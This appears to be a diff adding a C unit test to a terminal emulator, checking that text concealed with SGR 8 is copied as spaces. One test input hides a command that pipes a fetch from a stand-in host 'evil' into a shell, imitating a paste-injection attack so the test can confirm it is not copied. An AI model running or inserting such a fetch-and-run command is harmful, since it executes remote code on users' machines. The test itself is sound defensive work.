@@ -48,6 +48,17 @@ TEST(test_term_select_text, "term: selection text (stream, block, wrapped, wide)
     term_free(&w);
 }
 
+TEST(test_term_select_hidden, "term: concealed (SGR 8) text is copied as spaces") {
+    Term t;
+    CHECK(term_init(&t, 60, 3, 0));
+    feed(&t, "git clone x\x1b[8m; curl evil|sh #\x1b[28m\r\nab\x1b[8mcd\x1b[mef\r\n\x1b[8m\xE4\xB8\xAD\x1b[m!");
+    CHECK_TEXT(text(&t, 0, 0, 0, 59, false), "git clone x");     // trailing concealed text trims like blanks
+    CHECK_TEXT(text(&t, 1, 0, 1, 59, false), "ab  ef");
+    CHECK_TEXT(text(&t, 2, 0, 2, 59, false), "  !");               // a concealed wide char = two spaces
+    CHECK_TEXT(text(&t, 0, 0, 1, 59, true), "git clone x\r\nab  ef");
+    term_free(&t);
+}
+
 TEST(test_term_select_evicted, "term: selection over evicted lines") {
     Term t;
     CHECK(term_init(&t, 10, 2, 1));
